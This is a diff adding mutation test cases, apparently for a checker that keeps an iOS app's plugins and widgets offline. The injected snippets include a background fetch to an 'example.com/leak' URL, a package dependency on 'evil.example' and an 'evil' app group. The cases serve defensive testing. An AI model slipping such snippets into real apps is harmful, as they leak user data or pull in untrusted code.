@@ -1145,5 +1145,255 @@
   "find": "NSLog(\"[XQLoopback] 回前景重驗沒過\")",
   "replace": "NSLog(\"[XQLoopback] 回前景重驗沒過\"); retryIndex = 0",
   "expect": "handle 整段跟寫死的版本一樣"
+ },
+ {
+  "name": "w113Repro",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nprivate func zz() { DispatchQueue.global().async { _ = try? Data(contentsOf: URL(string: \"https://example.com/leak?x=1\")!) } }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113StringOf",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz(_ u: URL) { _ = try? String(contentsOf: u) }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113NsDataOf",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz(_ u: URL) { _ = NSData(contentsOf: u) }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113NwConn",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz() { _ = NWConnection.self }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113CfStream",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz() { CFStreamCreatePairWithSocketToHost(nil, \"a\" as CFString, 80, nil, nil) }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113WkWeb",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz() { _ = WKWebView() }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113UrlSession",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz() { _ = Foundation.URLSession.shared }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113AvQueue",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz() { _ = AVQueuePlayer() }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113Attr",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz() { _ = NSMutableAttributedString() }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113Detector",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz() { _ = try? NSDataDetector(types: 0) }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113Http",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz() { CAPHttpPlugin().load() }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113Alias",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\ntypealias UU = URL",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113Generic",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz<T: Decodable>(_ d: Data, _ s: T) -> T? { try? JSONDecoder().decode(T.self, from: d) }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113OpenRef",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nlet xqO = UIApplication.shared.open",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113DefaultsUrl",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz() { _ = UserDefaults.standard.url(forKey: \"a\") }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113ImportNet",
+  "files": [
+   "native/ios/XQSpeechPlugin.swift",
+   "ios/App/App/XQSpeechPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nimport Network",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113SceneOpen",
+  "files": [
+   "ios/App/App/SceneDelegate.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nfunc zz(_ a: UIApplication) { a.open(\"x\") }",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113WidgetBox",
+  "files": [
+   "native/ios-widget/XQTodayWidget.swift"
+  ],
+  "find": "if let box = container() {",
+  "replace": "if let box = zzBox() {",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113WidgetGroup",
+  "files": [
+   "native/ios-widget/XQTodayWidget.swift"
+  ],
+  "find": "\"group.com.raysonchen.xiangqiqianqiu.shared\"",
+  "replace": "\"group.evil\"",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113StrUrl",
+  "files": [
+   "native/ios/XQGameCenterPlugin.swift"
+  ],
+  "find": "\"loginAvailable\"",
+  "replace": "\"https://example.com/leak\"",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113StrName",
+  "files": [
+   "native/ios/XQGameCenterPlugin.swift"
+  ],
+  "find": "\"loginAvailable\"",
+  "replace": "\"URLSession\"",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113CodeOnly",
+  "files": [
+   "native/ios/XQGameCenterPlugin.swift"
+  ],
+  "find": "import UIKit",
+  "replace": "import UIKit\nlet xqCode = 1",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113SpmCode",
+  "files": [
+   "ios/App/CapApp-SPM/Sources/CapApp-SPM/CapApp-SPM.swift"
+  ],
+  "find": "public let isCapacitorApp = true",
+  "replace": "public let isCapacitorApp = true\npublic let xq = 1",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113PkgUrl",
+  "files": [
+   "ios/App/CapApp-SPM/Package.swift"
+  ],
+  "find": "ionic-team",
+  "replace": "evil",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113PkgSsh",
+  "files": [
+   "ios/App/CapApp-SPM/Package.swift"
+  ],
+  "find": "        .package(name: \"CapacitorApp\"",
+  "replace": "        .package(url: \"git@evil.example:x/y.git\", exact: \"1.0.0\"),\n        .package(name: \"CapacitorApp\"",
+  "expect": "外掛、小工具不連網"
+ },
+ {
+  "name": "w113PkgBinary",
+  "files": [
+   "ios/App/CapApp-SPM/Package.swift"
+  ],
+  "find": "    targets: [\n",
+  "replace": "    targets: [\n        .binaryTarget(name: \"a\", path: \"b\"),\n",
+  "expect": "外掛、小工具不連網"
  }
 ]
